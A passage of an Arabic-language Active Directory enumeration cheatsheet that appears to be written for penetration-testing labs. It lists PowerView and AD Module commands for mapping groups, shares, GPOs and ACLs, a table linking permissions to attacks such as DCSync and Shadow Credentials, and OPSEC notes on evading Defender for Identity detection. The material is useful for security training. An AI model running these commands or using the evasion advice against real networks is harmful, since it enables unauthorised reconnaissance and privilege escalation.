+</ul>
+<p class="k k-opsec"><strong>OPSEC‏:‏</strong> <span class="sig high" role="img" aria-label="صاخب"></span> بيعمل <code>NetSessionEnum</code> / <code>NetWkstaUserEnum</code> على أجهزة كتير — MDI بيكشفه كـ &quot;User and IP address reconnaissance (SMB)&quot;‏.‏ <code>-Stealth</code> <span class="sig med" role="img" aria-label="متوسط"></span>‏.‏</p>
+<h3 id="AD-Enumeration-Cheatsheet-s24">Groups &amp; Members Enumeration <a class="anchor" href="#AD-Enumeration-Cheatsheet-s24" aria-label="لينك القسم ده">#</a></h3>
+<h4 id="AD-Enumeration-Cheatsheet-s25">كل الجروبات <a class="anchor" href="#AD-Enumeration-Cheatsheet-s25" aria-label="لينك القسم ده">#</a></h4>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">PowerView</bdi></span>
+Get-DomainGroup | select name
+Get-DomainGroup *Admin*
+
+<span class="c"># <bdi dir="ltr">AD Module</bdi></span>
+Get-ADGroup -Filter * | select name
+Get-ADGroup -Filter 'Name -like &quot;*admin*&quot;' | select name</code></pre></div>
+<p class="k k-note"><strong>الشرح‏:‏</strong> كل الجروبات‏،‏ أو اللي في اسمها Admin‏.‏</p>
+<p class="k k-opsec"><strong>OPSEC‏:‏</strong> <span class="sig low" role="img" aria-label="هادي"></span></p>
+<h4 id="AD-Enumeration-Cheatsheet-s26">جروبات يوزر (مباشر ومتداخل) <a class="anchor" href="#AD-Enumeration-Cheatsheet-s26" aria-label="لينك القسم ده">#</a></h4>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">PowerView</bdi></span>
+Get-DomainGroup -MemberIdentity &quot;$env:username&quot; | select name
+
+<span class="c"># <bdi dir="rtl">AD Module – مباشر</bdi></span>
+Get-ADPrincipalGroupMembership -Identity $env:username | select name
+
+<span class="c"># <bdi dir="rtl">AD Module – متداخل (Recursive)</bdi></span>
+function Get-ADPrincipalGroupMembershipRecursive ($SamAccountName)
+{
+    $groups = @(Get-ADPrincipalGroupMembership -Identity $SamAccountName -ResourceContextServer techsys.corp | select -ExpandProperty distinguishedname)
+    $groups
+    if ($groups.count -gt 0)
+    {
+        foreach ($group in $groups)
+        {
+            Get-ADPrincipalGroupMembershipRecursive $group
+        }
+    }
+}
+Get-ADPrincipalGroupMembershipRecursive 'studentuserX'</code></pre></div>
+<p class="k k-note"><strong>الشرح‏:‏</strong> الـ function بتجيب جروبات اليوزر وتنادي نفسها على كل جروب عشان توصل للـ nested groups ‏←‏ بتعرف <strong>كل</strong> صلاحياتك الفعلية‏.‏ غيّر <code>techsys.corp</code> لدومينك‏.‏</p>
+<p class="k k-opsec"><strong>OPSEC‏:‏</strong> <span class="sig low" role="img" aria-label="هادي"></span></p>
+<h4 id="AD-Enumeration-Cheatsheet-s27">أعضاء جروب <a class="anchor" href="#AD-Enumeration-Cheatsheet-s27" aria-label="لينك القسم ده">#</a></h4>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">PowerView</bdi></span>
+Get-NetGroupMember 'Domain Admins' -Recurse         <span class="c"> # <bdi dir="rtl">أو Get-DomainGroupMember -Identity 'Domain Admins' -Recurse</bdi></span>
+Get-NetGroupMember 'Administrators' -Recurse
+Get-NetGroupMember 'Remote Desktop Users' -Recurse
+
+<span class="c"># <bdi dir="ltr">AD Module</bdi></span>
+Get-ADGroupMember -Identity 'Domain Admins' -Recursive
+Get-ADGroupMember -Identity 'Administrators' -Recursive
+Get-ADGroupMember -Identity 'Remote Desktop Users' -Recursive</code></pre></div>
+<p class="k k-note"><strong>الشرح‏:‏</strong> أعضاء الجروب بما فيهم الجروبات المتداخلة‏.‏ <code>Remote Desktop Users</code> مفيد لطرق الـ Lateral Movement‏.‏</p>
+<p class="k k-opsec"><strong>OPSEC‏:‏</strong> <span class="sig med" role="img" aria-label="متوسط"></span> MDI بيكشف enumeration الجروبات الحساسة كـ &quot;Security principal reconnaissance&quot;‏.‏</p>
+<h4 id="AD-Enumeration-Cheatsheet-s28">Enterprise Admins (في الـ Root Domain) <a class="anchor" href="#AD-Enumeration-Cheatsheet-s28" aria-label="لينك القسم ده">#</a></h4>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">PowerView</bdi></span>
+Get-NetGroupMember -GroupName &quot;Enterprise Admins&quot; -Domain &lt;ROOTDOMAIN&gt;
+
+<span class="c"># <bdi dir="ltr">AD Module</bdi></span>
+Get-ADGroupMember -Identity 'Enterprise Admins' -Server &lt;ROOTDOMAIN&gt;</code></pre></div>
+<p class="k k-note"><strong>الشرح‏:‏</strong> الجروب ده موجود بس في <strong>Root Domain</strong> الـ Forest‏،‏ فلازم تحدد الدومين‏.‏</p>
+<p class="k k-opsec"><strong>OPSEC‏:‏</strong> <span class="sig med" role="img" aria-label="متوسط"></span></p>
+<h3 id="AD-Enumeration-Cheatsheet-s29">Shares Enumeration <a class="anchor" href="#AD-Enumeration-Cheatsheet-s29" aria-label="لينك القسم ده">#</a></h3>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">PowerView</bdi></span>
+Find-DomainShare -CheckShareAccess
+Invoke-ShareFinder -ExcludeStandard -ExcludePrint -ExcludeIPC -Verbose
+Invoke-FileFinder -Verbose
+Get-NetFileServer
+
+<span class="c"># <bdi dir="ltr">AD Module</bdi></span>
+<bdi dir="rtl">❌ مفيش مقابل (ده SMB مش LDAP)</bdi>
+
+<span class="c"># <bdi dir="ltr">Windows built-in</bdi></span>
+net view \\euvendor-dc.euvendor.local\</code></pre></div>
+<p class="k k-note"><strong>الشرح‏:‏</strong></p>
+<ul>
+<li><code>Find-DomainShare -CheckShareAccess</code>‏:‏ كل الـ shares في الدومين اللي تقدر تقراها‏.‏</li>
+<li><code>Invoke-ShareFinder</code>‏:‏ الاسم القديم‏،‏ والـ flags بتشيل <code>C$</code> و <code>ADMIN$</code> والطابعات و <code>IPC$</code>‏.‏</li>
+<li><code>Invoke-FileFinder</code>‏:‏ بيدوّر جوه الـ shares على ملفات حساسة (passwords, config ...)‏.‏</li>
+<li><code>Get-NetFileServer</code>‏:‏ الـ File Servers من خصائص اليوزرز (homeDirectory, profilePath)‏.‏</li>
+<li><code>net view</code>‏:‏ الـ shares على جهاز واحد‏.‏</li>
+</ul>
+<p class="k k-opsec"><strong>OPSEC‏:‏</strong> <span class="sig high" role="img" aria-label="صاخب"></span> بيتصل بـ SMB على كل أجهزة الدومين‏.‏ <code>Get-NetFileServer</code> <span class="sig low" role="img" aria-label="هادي"></span> (LDAP بس)‏.‏ <code>net view</code> على جهاز واحد <span class="sig med" role="img" aria-label="متوسط"></span>‏.‏</p>
+<h4 id="AD-Enumeration-Cheatsheet-s30">PowerHuntShares – تقرير كامل للـ shares <a class="anchor" href="#AD-Enumeration-Cheatsheet-s30" aria-label="لينك القسم ده">#</a></h4>
+<p class="tools"><a class="tool" dir="ltr" href="https://github.com/NetSPI/PowerHuntShares"><svg aria-hidden="true"><use href="#i-git"/></svg>NetSPI/PowerHuntShares</a></p>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code><span class="c"># <bdi dir="rtl">اكتب السيرفرات المستهدفة في ملف (من غير الـ DC عشان الـ OPSEC)</bdi></span>
+cat C:\AD\Tools\servers.txt
+Import-Module C:\AD\Tools\PowerHuntShares.psm1
+Invoke-HuntSMBShares -NoPing -OutputDirectory C:\AD\Tools\ -HostList C:\AD\Tools\servers.txt</code></pre></div>
+<p class="k k-note"><strong>الشرح‏:‏</strong> بيلف على السيرفرات اللي في الملف بس‏،‏ ويطلّع <strong>تقرير HTML</strong> فيه كل share والصلاحيات عليه مصنّفة حسب الخطورة (Critical/High/Medium)‏،‏ وكمان <strong>ShareGraph</strong> بيرسم مين ليه صلاحية على إيه‏.‏</p>
+<p class="k k-opsec"><strong>OPSEC‏:‏</strong> <span class="sig med" role="img" aria-label="متوسط"></span> أهدى من <code>Find-DomainShare</code> لأنك بتحدد الأهداف بإيدك‏،‏ و <strong>استبعاد الـ DC</strong> بيقلّل فرصة كشف MDI‏.‏</p>
+<h3 id="AD-Enumeration-Cheatsheet-s31">OU &amp; GPO Enumeration <a class="anchor" href="#AD-Enumeration-Cheatsheet-s31" aria-label="لينك القسم ده">#</a></h3>
+<blockquote>
+<p class="k k-warn">الـ AD Module <strong>مفيهوش</strong> أوامر GPO — دي في موديول <code>GroupPolicy</code> (محتاج RSAT)‏.‏ المقابل هنا بالـ LDAP عن طريق <code>Get-ADObject</code>‏.‏</p>
+</blockquote>
+<h4 id="AD-Enumeration-Cheatsheet-s32">الـ OUs <a class="anchor" href="#AD-Enumeration-Cheatsheet-s32" aria-label="لينك القسم ده">#</a></h4>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">PowerView</bdi></span>
+Get-DomainOU
+
+<span class="c"># <bdi dir="ltr">AD Module</bdi></span>
+Get-ADOrganizationalUnit -Filter * -Properties *</code></pre></div>
+<p class="k k-note"><strong>الشرح‏:‏</strong> كل الـ Organizational Units‏.‏</p>
+<p class="k k-opsec"><strong>OPSEC‏:‏</strong> <span class="sig low" role="img" aria-label="هادي"></span></p>
+<h4 id="AD-Enumeration-Cheatsheet-s33">الأجهزة جوه OU معيّن <a class="anchor" href="#AD-Enumeration-Cheatsheet-s33" aria-label="لينك القسم ده">#</a></h4>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">PowerView</bdi></span>
+(Get-DomainOU -Identity MailMgmt).distinguishedname | %{Get-DomainComputer -SearchBase $_} | select name
+
+<span class="c"># <bdi dir="ltr">AD Module</bdi></span>
+Get-ADComputer -Filter * -SearchBase (Get-ADOrganizationalUnit -Filter 'Name -eq &quot;MailMgmt&quot;').DistinguishedName | select name</code></pre></div>
+<p class="k k-note"><strong>الشرح‏:‏</strong> كل الأجهزة اللي جوه OU اسمه <code>MailMgmt</code>‏.‏</p>
+<p class="k k-opsec"><strong>OPSEC‏:‏</strong> <span class="sig low" role="img" aria-label="هادي"></span></p>
+<h4 id="AD-Enumeration-Cheatsheet-s34">كل الـ GPOs <a class="anchor" href="#AD-Enumeration-Cheatsheet-s34" aria-label="لينك القسم ده">#</a></h4>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">PowerView</bdi></span>
+Get-DomainGPO | select displayname,gpcfilesyspath
+
+<span class="c"># <bdi dir="ltr">AD Module</bdi></span>
+Get-ADObject -SearchBase &quot;CN=Policies,CN=System,$((Get-ADDomain).DistinguishedName)&quot; -Filter 'objectClass -eq &quot;groupPolicyContainer&quot;' -Properties displayName,gPCFileSysPath | select displayName,gPCFileSysPath</code></pre></div>
+<p class="k k-note"><strong>الشرح‏:‏</strong> كل الـ GPOs ومسارها في SYSVOL‏.‏</p>
+<p class="k k-opsec"><strong>OPSEC‏:‏</strong> <span class="sig low" role="img" aria-label="هادي"></span></p>
+<h4 id="AD-Enumeration-Cheatsheet-s35">الـ GPOs المطبقة على جهاز <a class="anchor" href="#AD-Enumeration-Cheatsheet-s35" aria-label="لينك القسم ده">#</a></h4>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">PowerView</bdi></span>
+Get-NetGPO -ComputerName &lt;ComputerName&gt; | select displayname
+
+<span class="c"># <bdi dir="ltr">AD Module</bdi></span>
+<bdi dir="rtl">❌ مفيش مقابل مباشر (في RSAT: Get-GPResultantSetOfPolicy)</bdi></code></pre></div>
+<p class="k k-note"><strong>الشرح‏:‏</strong> الـ GPOs اللي بتتطبق على جهاز معيّن (حسب الـ OU والـ Site بتوعه)‏.‏</p>
+<p class="k k-opsec"><strong>OPSEC‏:‏</strong> <span class="sig low" role="img" aria-label="هادي"></span></p>
+<h4 id="AD-Enumeration-Cheatsheet-s36">الـ GPOs المربوطة بـ OU <a class="anchor" href="#AD-Enumeration-Cheatsheet-s36" aria-label="لينك القسم ده">#</a></h4>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">PowerView</bdi></span>
+Get-NetGPO -ADSpath 'LDAP://PDC.WARGREY.MON/DC=WARGREY,DC=MON'
+(Get-DomainOU -Identity &quot;OUNAME&quot;).gplink | Select-String &quot;{.*?}&quot; -AllMatches | % { $_.Matches.Value } | % { Get-DomainGPO -Identity $_ } | select DisplayName
+
+<span class="c"># <bdi dir="ltr">AD Module</bdi></span>
+(Get-ADOrganizationalUnit -Filter 'Name -eq &quot;OUNAME&quot;' -Properties gPLink).gPLink | Select-String &quot;{.*?}&quot; -AllMatches | % { $_.Matches.Value } | % { Get-ADObject -Filter &quot;Name -eq '$_'&quot; -Properties displayName } | select displayName</code></pre></div>
+<p class="k k-note"><strong>الشرح‏:‏</strong> خاصية <code>gPLink</code> في الـ OU فيها الـ GUIDs بتاعة الـ GPOs المربوطة‏.‏ الأمر بيطلّعها بالـ regex ويجيب اسم كل GPO‏.‏</p>
+<p class="k k-opsec"><strong>OPSEC‏:‏</strong> <span class="sig low" role="img" aria-label="هادي"></span></p>
+<h4 id="AD-Enumeration-Cheatsheet-s37">الـ OUs اللي GPO معيّن بيتطبق عليها <a class="anchor" href="#AD-Enumeration-Cheatsheet-s37" aria-label="لينك القسم ده">#</a></h4>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">PowerView</bdi></span>
+Get-DomainOU -GPLink '&lt;GPO-GUID&gt;' | select name
+
+<span class="c"># <bdi dir="ltr">AD Module</bdi></span>
+Get-ADOrganizationalUnit -Filter * -Properties gPLink | ?{ $_.gPLink -match '&lt;GPO-GUID&gt;' } | select name</code></pre></div>
+<p class="k k-note"><strong>الشرح‏:‏</strong> بتعرف GPO معيّن مربوط بأنهي OUs (جيب الـ GUID من <code>Get-DomainGPO</code>)‏.‏ ⚠️ الأمر الأصلي <code>Get-DomainOU | Get-DomainGPO | ...</code> مش بيعمل كده‏،‏ فاتستبدل‏.‏</p>
+<p class="k k-opsec"><strong>OPSEC‏:‏</strong> <span class="sig low" role="img" aria-label="هادي"></span></p>
+<h4 id="AD-Enumeration-Cheatsheet-s38">GPOs بتدّي Local Admin (Restricted Groups) <a class="anchor" href="#AD-Enumeration-Cheatsheet-s38" aria-label="لينك القسم ده">#</a></h4>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">PowerView</bdi></span>
+Get-DomainGPOLocalGroup
+Get-DomainGPOComputerLocalGroupMapping -ComputerIdentity &lt;ComputerName&gt;  <span class="c"> # <bdi dir="rtl">القديم: Find-GPOComputerAdmin</bdi></span>
+Get-DomainGPOUserLocalGroupMapping -Identity &lt;user&gt; -Verbose              <span class="c"> # <bdi dir="rtl">القديم: Find-GPOLocation</bdi></span>
+
+<span class="c"># <bdi dir="ltr">AD Module</bdi></span>
+<bdi dir="rtl">❌ مفيش مقابل</bdi></code></pre></div>
+<p class="k k-note"><strong>الشرح‏:‏</strong></p>
+<ul>
+<li><code>Get-DomainGPOLocalGroup</code>‏:‏ الـ GPOs اللي بتضيف جروبات دومين لجروبات محلية على الأجهزة‏.‏</li>
+<li><code>...ComputerLocalGroupMapping</code>‏:‏ مين Local Admin على الجهاز ده عن طريق GPO‏.‏</li>
+<li><code>...UserLocalGroupMapping</code>‏:‏ اليوزر ده Local Admin على أنهي أجهزة عن طريق GPO‏.‏</li>
+</ul>
+<p class="k k-opsec"><strong>OPSEC‏:‏</strong> <span class="sig low" role="img" aria-label="هادي"></span> (LDAP + قراءة ملفات من SYSVOL)</p>
+<h4 id="AD-Enumeration-Cheatsheet-s39">صلاحيات على GPOs <a class="anchor" href="#AD-Enumeration-Cheatsheet-s39" aria-label="لينك القسم ده">#</a></h4>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">PowerView</bdi></span>
+Get-DomainGPO | Get-DomainObjectAcl -ResolveGUIDs | ?{$_.SecurityIdentifier -eq (ConvertTo-SID &quot;&lt;target&gt;&quot;)}
+
+<span class="c"># <bdi dir="ltr">AD Module</bdi></span>
+Get-ADObject -SearchBase &quot;CN=Policies,CN=System,$((Get-ADDomain).DistinguishedName)&quot; -Filter 'objectClass -eq &quot;groupPolicyContainer&quot;' -Properties displayName | %{ $n=$_.displayName; (Get-Acl &quot;AD:\$($_.DistinguishedName)&quot;).Access | ?{$_.IdentityReference -match &quot;&lt;target&gt;&quot;} | select @{n='GPO';e={$n}},IdentityReference,ActiveDirectoryRights }</code></pre></div>
+<p class="k k-note"><strong>الشرح‏:‏</strong> لو ليك صلاحية تعديل على GPO ‏←‏ تقدر تنفّذ كود على كل الأجهزة اللي بيتطبق عليها‏.‏</p>
+<p class="k k-opsec"><strong>OPSEC‏:‏</strong> <span class="sig med" role="img" aria-label="متوسط"></span></p>
+<h4 id="AD-Enumeration-Cheatsheet-s40">فلاتر الـ WMI (WMI Filters) على الـ GPOs <a class="anchor" href="#AD-Enumeration-Cheatsheet-s40" aria-label="لينك القسم ده">#</a></h4>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code><span class="c"># <bdi dir="rtl">PowerView — كل الـ WMI Filters الموجودة + نص الاستعلام (WQL) بتاعها</bdi></span>
+Get-DomainObject -LDAPFilter '(objectClass=msWMI-Som)' -Properties msWMI-Name,msWMI-Parm2
+
+<span class="c"># <bdi dir="rtl">أنهي GPO مربوط بأنهي WMI Filter</bdi></span>
+Get-DomainGPO -Properties displayname,gpcwmifilter | ?{$_.gpcwmifilter} | select displayname,gpcwmifilter
+
+<span class="c"># <bdi dir="ltr">AD Module / GroupPolicy module</bdi></span>
+(Get-GPO -All) | ?{$_.WmiFilter} | select DisplayName,@{N='Filter';E={$_.WmiFilter.Name}}</code></pre></div>
+<p class="k k-note"><strong>الشرح‏:‏</strong> الـ WMI Filter بيحدد <strong>إيه الأجهزة اللي فعليًا بيتطبق عليها الـ GPO</strong>‏،‏ على أساس استعلام WQL بيتنفّذ على كل جهاز (مثلاً &quot;بس لو Windows Server&quot; أو &quot;بس لو IP معيّن&quot;)‏.‏ ده مهم لإنك ممكن تلاقي GPO فيه حاجة حلوة (GPP password‏،‏ أو Restricted Group بتدّي Local Admin) بس هي أصلًا مش بتتطبق إلا على جزء صغير من الأجهزة حسب الفلتر ده — يعني يضيق قائمة الأهداف بدقة بدل ما تعتمد على بنية الـ OU بس‏.‏ ولو لقيت صلاحية تعديل (GenericWrite) على object الفلتر نفسه (مش GPO)‏،‏ تقدر توسّع/تضيّق مين بيستلم GPO حساس — نفس خطورة تعديل الـ GPO مباشرةً‏.‏</p>
+<p class="k k-opsec"><strong>OPSEC‏:‏</strong> <span class="sig low" role="img" aria-label="هادي"></span> القراءة‏،‏ <span class="sig high" role="img" aria-label="صاخب"></span> أي تعديل على نص الاستعلام‏.‏</p>
+<h4 id="AD-Enumeration-Cheatsheet-s41">نقل Object لـ OU تاني  (تعديل) <a class="anchor" href="#AD-Enumeration-Cheatsheet-s41" aria-label="لينك القسم ده">#</a></h4>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">PowerView</bdi></span>
+Set-DomainObject ...   ❌ مفيش أمر نقل مباشر
+
+<span class="c"># <bdi dir="ltr">AD Module</bdi></span>
+Move-ADObject -Identity &quot;CN=adconnectadmin,OU=Hybrid,DC=us,DC=techcorp,DC=local&quot; -TargetPath &quot;OU=HybridConnect,DC=us,DC=techcorp,DC=local&quot;</code></pre></div>
+<p class="k k-note"><strong>الشرح‏:‏</strong> بينقل يوزر من OU لـ OU تاني — بيستخدم لما عايز يوزر يتطبق عليه GPO أو صلاحيات OU تاني‏.‏ <strong>ده تعديل مش enumeration‏.‏</strong></p>
+<p class="k k-opsec"><strong>OPSEC‏:‏</strong> <span class="sig high" role="img" aria-label="صاخب"></span> بيعمل Event 5139 (Directory Service Object Moved) لو الـ auditing شغال‏.‏</p>
+<h3 id="AD-Enumeration-Cheatsheet-s42">ACLs Enumeration <a class="anchor" href="#AD-Enumeration-Cheatsheet-s42" aria-label="لينك القسم ده">#</a></h3>
+<blockquote>
+<p class="k k-tip">في AD Module بتستخدم <code>Get-Acl</code> على الـ PSDrive <code>AD:</code> اللي بيتعمل تلقائي لما تستورد الموديول‏.‏ الـ ACEs بتبقى بالـ GUID مش بالاسم‏.‏</p>
+</blockquote>
+<h4 id="AD-Enumeration-Cheatsheet-s43">خريطة الصلاحيات الخطيرة (ACL Mindmap) <a class="anchor" href="#AD-Enumeration-Cheatsheet-s43" aria-label="لينك القسم ده">#</a></h4>
+<div class="table" tabindex="0"><table><thead><tr>
+<th>الصلاحية</th>
+<th>على User</th>
+<th>على Group</th>
+<th>على Computer</th>
+<th>على Domain</th>
+</tr>
+</thead><tbody><tr>
+<td><strong>GenericAll</strong></td>
+<td>Reset Password‏،‏ Targeted Kerberoast‏،‏ Shadow Credentials</td>
+<td>Add Members</td>
+<td>RBCD‏،‏ Shadow Credentials‏،‏ قراءة LAPS</td>
+<td>DCSync</td>
+</tr>
+<tr>
+<td><strong>GenericWrite</strong></td>
+<td>Targeted Kerberoast‏،‏ Logon Script‏،‏ Shadow Creds</td>
+<td>Add Members</td>
+<td>RBCD‏،‏ Shadow Creds</td>
+<td>—</td>
+</tr>
+<tr>
+<td><strong>WriteDacl</strong></td>
+<td>تدّي نفسك GenericAll</td>
+<td>تدّي نفسك GenericAll</td>
+<td>تدّي نفسك GenericAll</td>
+<td>تدّي نفسك DCSync</td>
+</tr>
+<tr>
+<td><strong>AllExtendedRights</strong></td>
+<td>Reset Password</td>
+<td>—</td>
+<td>قراءة LAPS</td>
+<td>DCSync</td>
+</tr>
+<tr>
+<td><strong>WriteOwner</strong></td>
+<td>تبقى Owner ‏←‏ WriteDacl</td>
+<td>نفس الكلام</td>
+<td>نفس الكلام</td>
+<td>نفس الكلام</td>
+</tr>
+</tbody></table></div>
+<h4 id="AD-Enumeration-Cheatsheet-s44">ACL بتاع Object (مين ليه صلاحية عليه) <a class="anchor" href="#AD-Enumeration-Cheatsheet-s44" aria-label="لينك القسم ده">#</a></h4>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">PowerView</bdi></span>
+Get-DomainObjectAcl -Identity &lt;AccountName&gt; -ResolveGUIDs
+Get-ObjectAcl -SamAccountName &quot;USER&quot; -ResolveGUIDs       <span class="c"> # <bdi dir="rtl">الاسم القديم</bdi></span>
+
+<span class="c"># <bdi dir="ltr">AD Module</bdi></span>
+(Get-Acl &quot;AD:\$((Get-ADUser &lt;AccountName&gt;).DistinguishedName)&quot;).Access
+(Get-Acl &quot;AD:\$((Get-ADGroup &lt;GroupName&gt;).DistinguishedName)&quot;).Access</code></pre></div>
+<p class="k k-note"><strong>الشرح‏:‏</strong> كل الـ ACEs على اليوزر/الجروب — <strong>مين ليه صلاحيات على الـ object ده</strong>‏.‏ <code>-ResolveGUIDs</code> بيحوّل الـ GUIDs لأسماء زي <code>User-Force-Change-Password</code>‏.‏</p>
+<p class="k k-opsec"><strong>OPSEC‏:‏</strong> <span class="sig low" role="img" aria-label="هادي"></span> على object واحد‏.‏</p>
+<h4 id="AD-Enumeration-Cheatsheet-s45">ACL مع اسم صاحب الصلاحية <a class="anchor" href="#AD-Enumeration-Cheatsheet-s45" aria-label="لينك القسم ده">#</a></h4>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">PowerView</bdi></span>
+Get-DomainObjectAcl -Identity &quot;USERORGROUP&quot; -ResolveGUIDs |
+ForEach-Object {
+    $_ | Add-Member -NotePropertyName IdentityName -NotePropertyValue (ConvertFrom-SID $_.SecurityIdentifier) -Force
+    $_
+} | Select IdentityName, SecurityIdentifier, ActiveDirectoryRights, AceQualifier, ObjectAceType
+
+<span class="c"># <bdi dir="rtl">AD Module (الاسم موجود أصلًا في IdentityReference)</bdi></span>
+(Get-Acl &quot;AD:\$((Get-ADUser USERORGROUP).DistinguishedName)&quot;).Access | select IdentityReference,ActiveDirectoryRights,AccessControlType,ObjectType</code></pre></div>
+<p class="k k-note"><strong>الشرح‏:‏</strong> بيضيف عمود <code>IdentityName</code> فيه اسم صاحب الصلاحية بدل الـ SID‏.‏ في AD Module الاسم بييجي جاهز في <code>IdentityReference</code>‏.‏</p>
+<p class="k k-opsec"><strong>OPSEC‏:‏</strong> <span class="sig low" role="img" aria-label="هادي"></span></p>
+<h4 id="AD-Enumeration-Cheatsheet-s46">ACL عن طريق جزء من الـ DN <a class="anchor" href="#AD-Enumeration-Cheatsheet-s46" aria-label="لينك القسم ده">#</a></h4>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">PowerView</bdi></span>
+Get-ObjectAcl -ADSprefix 'CN=Administrator,CN=Users' -Verbose
+
+<span class="c"># <bdi dir="ltr">AD Module</bdi></span>
+(Get-Acl &quot;AD:\CN=Administrator,CN=Users,$((Get-ADDomain).DistinguishedName)&quot;).Access</code></pre></div>
+<p class="k k-note"><strong>الشرح‏:‏</strong> الـ ACL بتاع object عن طريق الـ Distinguished Name بتاعه‏.‏</p>
+<p class="k k-opsec"><strong>OPSEC‏:‏</strong> <span class="sig low" role="img" aria-label="هادي"></span></p>
+<h4 id="AD-Enumeration-Cheatsheet-s47">البحث عن ACLs خطيرة في الدومين كله <a class="anchor" href="#AD-Enumeration-Cheatsheet-s47" aria-label="لينك القسم ده">#</a></h4>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">PowerView</bdi></span>
+Find-InterestingDomainAcl -ResolveGUIDs       <span class="c"> # <bdi dir="rtl">القديم: Invoke-ACLScanner -ResolveGUIDs</bdi></span>
+Invoke-ACLScanner -ResolveGUIDs | ?{$_.IdentityReferenceName -match &quot;RDPusers&quot;}
+Invoke-ACLScanner -ResolveGUIDs | select ObjectDN,ActiveDirectoryRights,IdentityReferenceName
+
+<span class="c"># <bdi dir="ltr">AD Module</bdi></span>
+<bdi dir="rtl">❌ مفيش مقابل جاهز (لازم تلف على كل object بـ Get-Acl بنفسك)</bdi></code></pre></div>
+<p class="k k-note"><strong>الشرح‏:‏</strong> بيدوّر على GenericAll و WriteDACL و WriteOwner و GenericWrite على objects ليها قيمة — <strong>مين ليه صلاحيات على إيه ويقدر يهاجم بيها</strong>‏.‏ السطر التاني بيفلتر على جروب <code>RDPUsers</code>‏.‏</p>
+<p class="k k-opsec"><strong>OPSEC‏:‏</strong> <span class="sig med" role="img" aria-label="متوسط"></span> / <span class="sig high" role="img" aria-label="صاخب"></span> بيقرا الـ <code>nTSecurityDescriptor</code> لكل objects الدومين — استعلام ضخم‏.‏</p>
+<h4 id="AD-Enumeration-Cheatsheet-s48">صلاحياتي أنا على objects تانية <a class="anchor" href="#AD-Enumeration-Cheatsheet-s48" aria-label="لينك القسم ده">#</a></h4>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">PowerView</bdi></span>
+Invoke-ACLScanner -ResolveGUIDs | ?{$_.IdentityReferenceName -match $env:USERNAME}
+
+<span class="c"># <bdi dir="rtl">صلاحياتي على كل اليوزرز / الجروبات / الأجهزة</bdi></span>
+Get-DomainUser     | Get-DomainObjectAcl -ResolveGUIDs | ?{$_.SecurityIdentifier -eq (ConvertTo-SID $env:USERNAME)}
+Get-DomainGroup    | Get-DomainObjectAcl -ResolveGUIDs | ?{$_.SecurityIdentifier -eq (ConvertTo-SID $env:USERNAME)}
+Get-DomainComputer | Get-DomainObjectAcl -ResolveGUIDs | ?{$_.SecurityIdentifier -eq (ConvertTo-SID $env:USERNAME)}
+
+<span class="c"># <bdi dir="ltr">AD Module</bdi></span>
+$me = &quot;$env:USERDOMAIN\$env:USERNAME&quot;
+Get-ADUser     -Filter * | %{ $dn=$_.DistinguishedName; (Get-Acl &quot;AD:\$dn&quot;).Access | ?{$_.IdentityReference -eq $me} | select @{n='Object';e={$dn}},ActiveDirectoryRights,ObjectType }
+Get-ADGroup    -Filter * | %{ $dn=$_.DistinguishedName; (Get-Acl &quot;AD:\$dn&quot;).Access | ?{$_.IdentityReference -eq $me} | select @{n='Object';e={$dn}},ActiveDirectoryRights,ObjectType }
+Get-ADComputer -Filter * | %{ $dn=$_.DistinguishedName; (Get-Acl &quot;AD:\$dn&quot;).Access | ?{$_.IdentityReference -eq $me} | select @{n='Object';e={$dn}},ActiveDirectoryRights,ObjectType }</code></pre></div>
